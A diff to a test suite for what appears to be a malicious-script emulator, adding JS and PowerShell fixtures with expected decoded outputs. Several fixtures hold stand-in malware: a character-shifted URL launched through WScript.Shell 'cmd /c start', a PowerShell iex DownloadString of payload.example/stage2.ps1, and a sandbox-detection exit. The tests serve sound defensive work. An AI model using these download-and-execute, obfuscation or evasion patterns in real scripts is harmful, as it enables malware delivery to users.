@@ -280,6 +280,10 @@ const JS = {
   'a call through a key not known on an array of a thousand functions': { tag: 'js', src: () => 'var t = []; for (var j = 0; j < 1000; j++) t.push(function () { x++; }); var x = 0; eval("1"); for (var k = 0; k < 1000; k++) t[Math.random()]();' },
   'sort with a comparator on a big array in a loop': { tag: 'js', src: () => 'var a = []; for (var j = 0; j < 200000; j++) a.push(j); eval("1"); for (var k = 0; k < 1000; k++) a.sort(function (p, q) { return q - p; });' },
   'sort of half a million strings': { tag: 'js', src: () => 'var a = []; for (var j = 0; j < 500000; j++) a.push("s" + (j * 7919 % 500000)); eval("1"); a.sort(); a.sort(); a.sort();' },
+  'split with a sticky pattern on long text': { tag: 'js', src: () => 'eval("1"); var s = new Array(200000).join("a"); var r = s.split(/a[ab]*c|b/y); var q = s.split(/^a[ab]*c|b/y);' },
+  'a getter that loops, read in a loop': { tag: 'js', src: () => 'var o = {}, n = 0; Object.defineProperty(o, "x", { get: function () { var s = 0; for (var i = 0; i < 300; i++) s += i; n++; return s; } }); eval("1"); for (var i = 0; i < 100000; i++) n = o.x;' },
+  'an array no longer known converted in a loop, sixteen toStrings that loop': { tag: 'js', src: () => Array.from({ length: 16 }, (_, i) => 'function T' + i + '() {} T' + i + '.prototype.toString = function () { var s = ""; for (var i = 0; i < 300; i++) s += "a"; return s; };').join('\n') + '\nvar j = []; eval("1"); if (Math.random()) j.push(1); var t; for (var i = 0; i < 100000; i++) t = j + "";' },
+  'a reviver of sixteen in a loop': { tag: 'js', src: () => 'var k = 0, cb = []; for (var j = 0; j < 16; j++) cb.push(function (a, b) { var s = 0; for (var i = 0; i < 300; i++) s += i; k = s + j; return b; }); eval("1"); for (var i = 0; i < 100000; i++) JSON.parse("{}", cb[i % 16]);' },
   'arguments written in a loop in a function called often': { tag: 'js', src: () => 'function f(a, b, c) { for (var i = 0; i < 100; i++) { arguments[i % 3] = i; a = b; } return a; } eval("1"); for (var k = 0; k < 30000; k++) f(1, 2, 3);' },
 };
 
@@ -313,6 +317,22 @@ const COST = {
       + nestLoops(5, (i) => 'for (var k' + i + ' in x.L' + i + ') {', '  F(k1);') + '\n' + JS_TAIL },
   'JS: twenty guards that return, in a function': { lang: 'js', maxSteps: 5000, want: "'cmd /c start http://payload.example/stage2.js'",
     src: () => 'function main() {\n' + Array.from({ length: 20 }, (_, i) => 'if (WScript.Arguments.length > ' + i + ') return;').join('\n') + '\n' + JS_TAIL + '\n}\nmain();' },
+  // Shapes real code has, that must not lose what follows them: a
+  // TypeScript class with an accessor, a CommonJS header, a switch with a
+  // guard in a case, an array no longer known converted where the script
+  // has a toString of its own, a reviver.
+  'JS: a class with an accessor defined on its prototype': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'var C = (function () { function C(s) { this.s = s; } Object.defineProperty(C.prototype, "name", { get: function () { return this.s; }, enumerable: false, configurable: true });'
+      + ' C.prototype.run = function (a) { var o = ""; for (var i = 0; i < a.length; i++) o += String.fromCharCode(a[i] - this.s); return o; }; return C; }());\n'
+      + "var exports = {}; Object.defineProperty(exports, '__esModule', { value: true }); exports.c = new C(1);\n"
+      + "var u = exports.c.run([105,117,117,113,59,48,48,113,98,122,109,112,98,101,47,102,121,98,110,113,109,102,48,116,117,98,104,102,51,47,107,116]);\n"
+      + "new ActiveXObject('WScript.Shell').Run('cmd /c start ' + u);" },
+  'JS: an array no longer known converted, a toString that calls, a reviver': { lang: 'js', maxSteps: 3000, want: "'cmd /c start http://payload.example/stage2.js'",
+    src: () => 'function U(p) { this.p = p; } U.prototype.toString = function () { return this.p.join(""); };\nvar j = []; if (WScript.Arguments.length) j.push(1); var t = j + "";\n'
+      + 'var c = JSON.parse("{}", function (k, v) { return v; });\n' + JS_TAIL },
+  'PS: a switch over values with a guard in a case': { lang: 'ps', maxSteps: 3000, want: "'http://payload.example/stage2.ps1?id=1'",
+    src: () => "$parts = @('http://', 'payload.example', '/stage2.ps1'); $u = ''\nswitch ($parts) { 'http://' { $u += $_; if (Test-Path 'C:\\sandbox') { exit } } default { $u += $_ } }\n"
+      + "$full = $u + '?id=1'\niex ((New-Object Net.WebClient).DownloadString($full))" },
 };
 for (const [name, c] of Object.entries(COST)) {
   if (c.lang === 'ps') PS[name] = c.src;
